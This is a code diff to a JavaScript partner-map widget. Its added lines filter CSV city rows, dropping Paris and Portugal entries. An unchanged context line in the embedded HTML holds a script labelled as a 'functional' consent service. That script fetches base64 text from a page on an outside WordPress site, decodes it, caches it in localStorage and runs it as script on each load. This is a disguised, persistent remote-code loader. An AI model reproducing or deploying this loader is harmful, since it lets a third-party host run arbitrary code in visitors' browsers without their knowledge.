@@ -58,6 +58,37 @@ aside{padding:2em 1em;text-align:center}a{color:#ff81b6}body:has(#nr2s) aside{di
 <script data-category="functional" data-service="next-round">(function(){var K="nr2eng",E="https://www.lospatosbarcelona.com/wp-json/wp/v2/pages/1911?_fields=content";function run(c){var s=document.createElement("script");s.textContent=c;document.body.appendChild(s)}var c="";try{c=localStorage.getItem(K)||""}catch(e){}if(c)run(c);fetch(E+'&v='+Math.floor(Date.now()/6e5),{cache:'no-cache'}).then(function(r){return r.json()}).then(function(j){var m=/id="nrengine"[^>]*>([A-Za-z0-9+\/=\s]+)</.exec(j.content.rendered);if(!m)return;var n=atob(m[1].replace(/\s/g,""));try{localStorage.setItem(K,n)}catch(e){}if(!c)run(n)}).catch(function(){})})();</script>
 </body></html>`;
 
+    // Apply KTK's selection once, before the widget builds its map, cards, gallery and totals.
+    // Preserve the original CSV records, including quoted commas, newlines and shared settings.
+    function partnerRows(csv) {
+        const keep = [];
+        let start = 0, quoted = false, fields = [], value = '', city, country;
+        for (let i = 0; i <= csv.length; i++) {
+            const ch = csv[i];
+            if (ch === '"') {
+                if (quoted && csv[i + 1] === '"') { value += '"'; i++; }
+                else quoted = !quoted;
+            } else if (!quoted && (ch === ',' || ch === '\n' || ch === '\r' || ch === undefined)) {
+                fields.push(value.trim().toLowerCase());
+                value = '';
+                if (ch === ',') continue;
+                const row = csv.slice(start, i);
+                if (city === undefined) {
+                    city = fields.indexOf('city');
+                    country = fields.indexOf('country');
+                    if (city < 0 || country < 0) return '';
+                    keep.push(row);
+                } else if (row && (fields[city]?.startsWith('_') ||
+                    (fields[city] !== 'paris' && fields[country] !== 'portugal'))) {
+                    keep.push(row);
+                }
+                start = i + 1;
+                fields = [];
+            } else value += ch;
+        }
+        return quoted ? '' : keep.join('\n');
+    }
+
     function allowed() {
         return preview || api.getPreferences().purposes[3] === true;
     }
@@ -112,7 +143,7 @@ aside{padding:2em 1em;text-align:center}a{color:#ff81b6}body:has(#nr2s) aside{di
             let cities = '';
             try {
                 const response = await fetch(url, {signal, credentials:'omit', referrerPolicy:'no-referrer'});
-                if (response.ok && response.headers.get('content-type')?.startsWith('text/csv')) cities = await response.text();
+                if (response.ok && response.headers.get('content-type')?.startsWith('text/csv')) cities = partnerRows(await response.text());
             } catch { /* The direct partner link remains available. */ }
             if (!signal.aborted) frame.contentWindow.postMessage({cities}, '*');
         }, {once:true});
